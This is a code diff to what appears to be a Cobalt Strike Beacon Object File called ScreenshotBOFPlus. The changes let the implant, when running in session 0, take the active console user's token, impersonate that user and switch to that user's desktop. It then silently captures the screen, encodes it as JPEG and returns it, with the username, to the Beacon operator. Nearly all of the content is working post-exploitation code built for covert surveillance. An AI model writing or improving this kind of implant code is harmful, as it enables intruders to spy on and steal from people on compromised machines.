@@ -4,6 +4,7 @@
 #include <Objbase.h>
 #include <wincodec.h>
 #include <Winerror.h>
+#include <WtsApi32.h>
 #include <assert.h>
 #include <windows.h>
 #include <wchar.h>
@@ -32,18 +33,34 @@ WINBASEAPI void __cdecl MSVCRT$memset(void* dest, int c, size_t count);
 WINBASEAPI int __cdecl MSVCRT$_snprintf(char*, size_t, const char*, ...);
 DECLSPEC_IMPORT BOOL     WINAPI   KERNEL32$ProcessIdToSessionId(DWORD, DWORD*);
 DECLSPEC_IMPORT DWORD    WINAPI   KERNEL32$GetCurrentProcessId();
+DECLSPEC_IMPORT DWORD    WINAPI   KERNEL32$GetCurrentThreadId();
+DECLSPEC_IMPORT DWORD    WINAPI   KERNEL32$WTSGetActiveConsoleSessionId();
 DECLSPEC_IMPORT HRESULT  WINAPI   OLE32$CoInitializeEx(LPVOID, DWORD);
 DECLSPEC_IMPORT int WINAPI User32$GetSystemMetrics(int nIndex);
 DECLSPEC_IMPORT HDC WINAPI User32$GetDC(HWND hWnd);
+DECLSPEC_IMPORT HDESK WINAPI User32$OpenInputDesktop(DWORD, BOOL, ACCESS_MASK);
+DECLSPEC_IMPORT BOOL WINAPI User32$SetThreadDesktop(HDESK);
+DECLSPEC_IMPORT HWINSTA WINAPI User32$OpenWindowStationW(LPCWSTR, BOOL, ACCESS_MASK);
+DECLSPEC_IMPORT BOOL WINAPI User32$SetProcessWindowStation(HWINSTA);
+DECLSPEC_IMPORT BOOL WINAPI User32$CloseDesktop(HDESK);
+DECLSPEC_IMPORT BOOL WINAPI User32$CloseWindowStation(HWINSTA);
+DECLSPEC_IMPORT HWINSTA WINAPI User32$GetProcessWindowStation();
+DECLSPEC_IMPORT HDESK WINAPI User32$GetThreadDesktop(DWORD);
 DECLSPEC_IMPORT HDC WINAPI GDI32$CreateCompatibleDC(HDC hdc);
 DECLSPEC_IMPORT int WINAPI GDI32$GetDeviceCaps(HDC hdc,int index);
 DECLSPEC_IMPORT char* WINAPI MSVCRT$getenv(const char* varname);
+DECLSPEC_IMPORT BOOL WINAPI ADVAPI32$ImpersonateLoggedOnUser(HANDLE hToken);
+DECLSPEC_IMPORT BOOL WINAPI ADVAPI32$RevertToSelf();
+DECLSPEC_IMPORT BOOL WINAPI KERNEL32$CloseHandle(HANDLE hObject);
+DECLSPEC_IMPORT BOOL WINAPI WTSAPI32$WTSQueryUserToken(ULONG SessionId, PHANDLE phToken);
 DECLSPEC_IMPORT HBITMAP WINAPI GDI32$CreateCompatibleBitmap(HDC hdc, int cx, int cy);
 DECLSPEC_IMPORT HGDIOBJ WINAPI GDI32$SelectObject(HDC hdc, HGDIOBJ h);
 DECLSPEC_IMPORT BOOL WINAPI GDI32$BitBlt(HDC hdc, int x, int y, int cx, int cy, HDC hdcSrc, int x1, int y1, DWORD rop);
 DECLSPEC_IMPORT int WINAPI GDI32$GetObjectW(HANDLE h, int c, LPVOID pv);
 DECLSPEC_IMPORT HRESULT  WINAPI   OLE32$CoCreateInstance(REFCLSID rclsid, LPUNKNOWN pUnkOuter, DWORD dwClsContext, REFIID riid, LPVOID* ppv);
+DECLSPEC_IMPORT void WINAPI OLE32$CoUninitialize();
 DECLSPEC_IMPORT HGDIOBJ WINAPI GDI32$DeleteObject(HGDIOBJ ho);
+DECLSPEC_IMPORT BOOL WINAPI GDI32$DeleteDC(HDC hdc);
 DECLSPEC_IMPORT int WINAPI User32$ReleaseDC(HWND hWnd, HDC  hDC);
 
 void SendScreenshot(char* jpg, int jpgLen, int session, char* windowTitle, int titleLen, char* username, int usernameLen) {
@@ -53,6 +70,10 @@ void SendScreenshot(char* jpg, int jpgLen, int session, char* windowTitle, int t
     int i;
     messageLength = 4 + jpgLen + 4 + 4 + titleLen + 4 + usernameLen;
     packedData = (char*)MSVCRT$malloc(messageLength);
+    if (!packedData) {
+        BeaconPrintf(CALLBACK_ERROR, "Failed to allocate screenshot buffer.\n");
+        return;
+    }
     packedData[0] = jpgLen & 0xFF;
     packedData[1] = (jpgLen >> 8) & 0xFF;
     packedData[2] = (jpgLen >> 16) & 0xFF;
@@ -89,18 +110,14 @@ void SendScreenshot(char* jpg, int jpgLen, int session, char* windowTitle, int t
 }
 
 
-int go()
+void go(char* args, int len)
 {
-    HANDLE hDIB;
-    HANDLE hFile;
+    UNREFERENCED_PARAMETER(args);
+    UNREFERENCED_PARAMETER(len);
     DWORD dwBmpSize;
-    DWORD dwSizeofDIB;
-    DWORD dwBytesWritten;
     HBITMAP hbmScreen = NULL;
     BITMAP bmpScreen;
-    BITMAPFILEHEADER bmfHeader;
     BITMAPINFOHEADER bi;
-    CHAR* lpbitmap;
     BITMAP bm_info = { 0 };
     IWICImagingFactory* factory = NULL;
     IWICBitmap* wic_bitmap = NULL;
@@ -108,31 +125,80 @@ int go()
     IWICBitmapEncoder* encoder = NULL;
     IWICBitmapFrameEncode* frame = NULL;
     HRESULT hr = S_OK;
-    BYTE* Memory;
+    BYTE* Memory = NULL;
     LARGE_INTEGER pos;
     ULARGE_INTEGER size;
+    HDESK inputDesktop = NULL;
+    HDESK originalDesktop = NULL;
+    HWINSTA winSta = NULL;
+    HWINSTA originalWinSta = NULL;
+    HANDLE userToken = NULL;
+    BOOL impersonated = FALSE;
     char* user = (char*)MSVCRT$getenv("USERNAME");
     char title[] = "ScreenshotBOFPlus";
+    DWORD activeSession = 0xFFFFFFFF;
+    BOOL switchedDesktopContext = FALSE;
+    BOOL comInitialized = FALSE;
+
+    if (!user) {
+        user = "SYSTEM";
+    }
+
     int userLength = MSVCRT$_snprintf(NULL, 0, "%s", user);
     int titleLength = MSVCRT$_snprintf(NULL, 0, "%s", title);
     DWORD session = -1;
     //INT width = User32$GetSystemMetrics(SM_CXSCREEN);
     //INT height = User32$GetSystemMetrics(SM_CYSCREEN);
-    HDC hdcScreen = User32$GetDC(NULL);
-    INT width = GDI32$GetDeviceCaps(hdcScreen, DESKTOPHORZRES); //get full screen
-    INT height = GDI32$GetDeviceCaps(hdcScreen, DESKTOPVERTRES); //get full screen
-    HDC hdcMemDC = GDI32$CreateCompatibleDC(hdcScreen);
+    HDC hdcScreen = NULL;
+    HDC hdcMemDC = NULL;
+    INT width = 0;
+    INT height = 0;
 
     KERNEL32$ProcessIdToSessionId(KERNEL32$GetCurrentProcessId(), &session);
+    originalWinSta = User32$GetProcessWindowStation();
+    originalDesktop = User32$GetThreadDesktop(KERNEL32$GetCurrentThreadId());
 
-    if (session == 0){ //can't get screenshot from console session
-        BeaconPrintf(CALLBACK_ERROR, "Can't get screenshot from console session!\n");
+    if (session == 0) {
+        activeSession = KERNEL32$WTSGetActiveConsoleSessionId();
+        if (activeSession != 0xFFFFFFFF && activeSession != 0) {
+            if (WTSAPI32$WTSQueryUserToken(activeSession, &userToken)) {
+                if (ADVAPI32$ImpersonateLoggedOnUser(userToken)) {
+                    impersonated = TRUE;
+                    session = activeSession;
+
+                    winSta = User32$OpenWindowStationW(L"winsta0", FALSE, WINSTA_ENUMDESKTOPS | WINSTA_ENUMERATE | WINSTA_READATTRIBUTES | WINSTA_READSCREEN);
+                    if (winSta && User32$SetProcessWindowStation(winSta)) {
+                        inputDesktop = User32$OpenInputDesktop(0, FALSE, GENERIC_ALL);
+                        if (inputDesktop && User32$SetThreadDesktop(inputDesktop)) {
+                            switchedDesktopContext = TRUE;
+                        }
+                    }
+                }
+            }
+        }
+    }
+
+    if (session == 0) {
+        BeaconPrintf(CALLBACK_ERROR, "Can't get screenshot from session 0 and no active interactive user session was found.\n");
+        goto done;
+    }
+
+    if (!switchedDesktopContext && activeSession != 0xFFFFFFFF) {
+        BeaconPrintf(CALLBACK_ERROR, "Found active session %d but failed to switch to its desktop context.\n", activeSession);
         goto done;
     }
     else{
         BeaconPrintf(CALLBACK_OUTPUT_UTF8, "Ready to get screenshot from session:%d!\n", session);
     }
 
+
+    hdcScreen = User32$GetDC(NULL);
+    if (!hdcScreen) {
+        goto done;
+    }
+    width = GDI32$GetDeviceCaps(hdcScreen, DESKTOPHORZRES); //get full screen
+    height = GDI32$GetDeviceCaps(hdcScreen, DESKTOPVERTRES); //get full screen
+    hdcMemDC = GDI32$CreateCompatibleDC(hdcScreen);
 
     if (!hdcMemDC)
     {
@@ -167,9 +233,15 @@ int go()
     bi.biClrUsed = 0;
     bi.biClrImportant = 0;
     dwBmpSize = ((bmpScreen.bmWidth * bi.biBitCount + 31) / 32) * 4 * bmpScreen.bmHeight;
-    Memory = MSVCRT$malloc(dwBmpSize / 6);
-    MSVCRT$memset(Memory, 0, dwBmpSize / 6);
+    Memory = MSVCRT$malloc(dwBmpSize);
+    if (!Memory) {
+        goto done;
+    }
+    MSVCRT$memset(Memory, 0, dwBmpSize);
     hr = OLE32$CoInitializeEx(NULL, COINIT_APARTMENTTHREADED | COINIT_DISABLE_OLE1DDE);
+    if (SUCCEEDED(hr)) {
+        comInitialized = TRUE;
+    }
     if (!GDI32$GetObjectW(hbmScreen, sizeof(bm_info), &bm_info)) {
         hr = E_FAIL;
     }
@@ -189,7 +261,7 @@ int go()
         hr = IWICImagingFactory_CreateStream(factory, &stream);
     }
     if (SUCCEEDED(hr)) {
-        hr = IWICStream_InitializeFromMemory(stream, Memory, dwBmpSize / 6);
+        hr = IWICStream_InitializeFromMemory(stream, Memory, dwBmpSize);
     }
     encoder = NULL;
     if (SUCCEEDED(hr)) {
@@ -221,9 +293,17 @@ int go()
     if (SUCCEEDED(hr)) {
         hr = IWICBitmapEncoder_Commit(encoder);
     }
-    pos.QuadPart = 0;
-    IStream_Seek(stream, pos, STREAM_SEEK_CUR, &size);
-    SendScreenshot((char*)Memory, size.QuadPart, session, (char*)title, titleLength, (char*)user, userLength);
+    if (SUCCEEDED(hr)) {
+        pos.QuadPart = 0;
+        hr = IStream_Seek((IStream*)stream, pos, STREAM_SEEK_CUR, &size);
+    }
+    if (SUCCEEDED(hr)) {
+        SendScreenshot((char*)Memory, size.QuadPart, session, (char*)title, titleLength, (char*)user, userLength);
+    } else {
+        BeaconPrintf(CALLBACK_ERROR, "Screenshot encode failed: 0x%08lx\n", hr);
+    }
+
+done:
     if (frame) {
         IWICBitmapFrameEncode_Release(frame);
     }
@@ -239,10 +319,32 @@ int go()
     if (factory) {
         IWICImagingFactory_Release(factory);
     }
-    MSVCRT$free(Memory); //fix memory leaks
-done:
+    if (comInitialized) {
+        OLE32$CoUninitialize();
+    }
+    if (Memory) {
+        MSVCRT$free(Memory);
+    }
+    if (originalDesktop && switchedDesktopContext) {
+        User32$SetThreadDesktop(originalDesktop);
+    }
+    if (originalWinSta && switchedDesktopContext) {
+        User32$SetProcessWindowStation(originalWinSta);
+    }
+    if (impersonated) {
+        ADVAPI32$RevertToSelf();
+    }
+    if (userToken) {
+        KERNEL32$CloseHandle(userToken);
+    }
+    if (inputDesktop) {
+        User32$CloseDesktop(inputDesktop);
+    }
+    if (winSta) {
+        User32$CloseWindowStation(winSta);
+    }
     GDI32$DeleteObject(hbmScreen);
-    GDI32$DeleteObject(hdcMemDC);
+    GDI32$DeleteDC(hdcMemDC);
     User32$ReleaseDC(NULL, hdcScreen);
-    return 0;
+    return;
 }
